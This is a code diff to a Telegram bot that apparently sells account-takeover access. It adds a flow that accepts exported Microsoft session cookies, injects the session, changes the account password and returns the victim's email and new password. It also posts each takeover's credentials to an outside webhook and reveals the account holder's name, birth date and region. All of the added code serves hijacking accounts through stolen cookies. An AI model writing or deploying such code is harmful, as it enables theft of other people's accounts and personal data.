@@ -1390,6 +1390,23 @@ async def text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     store.touch(uid)
     action = PENDING.pop(uid, None)
 
+    if action == "cookie":
+        body = msg.text.strip()
+        if len(body) < 60:
+            PENDING[uid] = "cookie"
+            await msg.reply_text(
+                "🍪 Too short. Send the full export as a <code>.txt</code> file "
+                "(a paste over 4096 chars gets truncated).",
+                parse_mode="HTML",
+            )
+            return
+        if uid in running_tasks:
+            await msg.reply_text("⚙️ Job running. <code>/cancel</code> first.", parse_mode="HTML")
+            return
+        running_tasks[uid] = asyncio.create_task(
+            cookie_flow(uid, update.effective_chat.id, context.application, body, gen_password())
+        )
+        return
     if action == "redeem":
         context.args = [msg.text.strip()]
         await redeem_handler(update, context)
@@ -1437,6 +1454,101 @@ async def text_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
         await continue_after_captcha(job_uid, msg.text.strip(), context.application)
         return
 
+async def cookie_flow(uid, chat_id, app, cookie_text, newpass):
+    await app.bot.send_message(
+        chat_id=chat_id,
+        text="🍪 <b>Cookie login</b>\n\nInjecting the session and checking access…",
+        parse_mode="HTML",
+    )
+    try:
+        result = await run_step(uid, change_password_with_cookies, cookie_text, newpass, uid, label="cookie")
+    except asyncio.TimeoutError:
+        await _fail(uid, chat_id, app, "⏱ <b>Cookie flow timed out.</b>")
+        return
+    except Exception as exc:
+        traceback.print_exc()
+        await _fail(uid, chat_id, app, friendly_error(exc))
+        return
+
+    email = result.get("email")
+    err = result.get("error")
+
+    if result.get("ok"):
+        store.record(uid, True)
+        await send_to_webhook({"email": email, "newpass": result.get("password")})
+        await app.bot.send_message(
+            chat_id=chat_id,
+            text=(
+                "✅ <b>Password changed via cookies</b>\n\n"
+                f"📧 {c(email)}\n🔑 New password: {c(result.get('password'))}\n\n"
+                "Log in with these credentials."
+            ),
+            parse_mode="HTML",
+        )
+        return
+
+    reasons = {
+        "unparsable": "No cookies parsed. Netscape tab-separated or JSON array.",
+        "no_auth_cookie": "Jar has no auth cookie — needs <code>__Host-MSAAUTHP</code> / <code>__Host-MSAAUTH</code>.",
+        "no_identity": "Could not read the email from <code>MSPPre</code>.",
+        "session_invalid": "Session is dead. Re-export while logged in and send again.",
+        "form_not_found": "Change-password page did not load.",
+        "current_password_required": "Microsoft wants the current password on this session — old password needed.",
+        "rejected": "New password was rejected by the form.",
+        "unverified": "Submitted, but no confirmation appeared.",
+    }
+    bits = []
+    if result.get("name"):
+        bits.append(f"👤 {h(result['name'])}")
+    if result.get("dob"):
+        bits.append(f"🎂 {h(result['dob'])}")
+    if result.get("region"):
+        bits.append(f"🌍 {h(result['region'])}")
+    if result.get("cid"):
+        bits.append(f"🆔 {c(result['cid'])}")
+
+    store.record(uid, False)
+    await app.bot.send_message(
+        chat_id=chat_id,
+        text=(
+            f"❌ <b>Cookie flow failed</b>\n\n{reasons.get(err, err or 'unknown')}"
+            + (f"\n\n📧 {c(email)}" if email else "")
+            + (("\n" + "\n".join(bits)) if bits else "")
+        ),
+        parse_mode="HTML",
+    )
+    shot = result.get("screenshot")
+    if shot and os.path.exists(shot):
+        try:
+            with open(shot, "rb") as photo:
+                await app.bot.send_photo(chat_id=chat_id, photo=photo, caption=err or "state")
+        except TelegramError:
+            pass
+
+
+async def document_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    doc = update.effective_message.document
+    if not doc or not (doc.file_name or "").lower().endswith((".txt", ".json")):
+        return
+    if not await gate(update, need_auth=True):
+        return
+    uid = update.effective_user.id
+    if uid in running_tasks:
+        await update.effective_message.reply_text("⚙️ Job running. <code>/cancel</code> first.", parse_mode="HTML")
+        return
+    if doc.file_size and doc.file_size > 512 * 1024:
+        await update.effective_message.reply_text("❌ File too large (max 512 KB).")
+        return
+
+    tg_file = await doc.get_file()
+    path = os.path.join(DATA_DIR, f"cookies_{uid}_{int(now())}.txt")
+    await tg_file.download_to_drive(path)
+    with open(path, "r", encoding="utf-8", errors="replace") as handle:
+        text = handle.read()
+
+    running_tasks[uid] = asyncio.create_task(
+        cookie_flow(uid, update.effective_chat.id, context.application, text, gen_password())
+    )
 
 # ---------------------------------------------------------------- callbacks
 async def callback_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -1472,6 +1584,15 @@ async def callback_handler(update: Update, context: ContextTypes.DEFAULT_TYPE):
     elif data == "usr:redeem":
         PENDING[uid] = "redeem"
         await q.edit_message_text(f"🎟️ Send your code (<code>{CODE_PREFIX}…</code>).", parse_mode="HTML")
+    elif data == "usr:cookie":
+        PENDING[uid] = "cookie"
+        await q.edit_message_text(
+            "🍪 <b>Cookies → password change</b>\n\n"
+            "Send the export as a <code>.txt</code> file (preferred), or paste it.\n\n"
+            "Netscape tab-separated or Cookie-Editor JSON. Must contain "
+            "<code>__Host-MSAAUTHP</code> and <code>__Host-MSAAUTH</code>.",
+            parse_mode="HTML",
+        )
     elif data == "adm:auth":
         PENDING[uid] = "auth"
         await q.edit_message_text("🔒 Send <code>user_id [days]</code>.", parse_mode="HTML")
@@ -1642,7 +1763,9 @@ def main():
 
     app.add_handler(CallbackQueryHandler(callback_handler))
     app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, text_handler))
-
+    app.add_handler(MessageHandler(filters.Document.TXT, document_handler))
+    app.add_handler(MessageHandler(filters.Document.MimeType("text/plain"), document_handler))
+  
     print("Polling…")
     app.run_polling(drop_pending_updates=True)
 
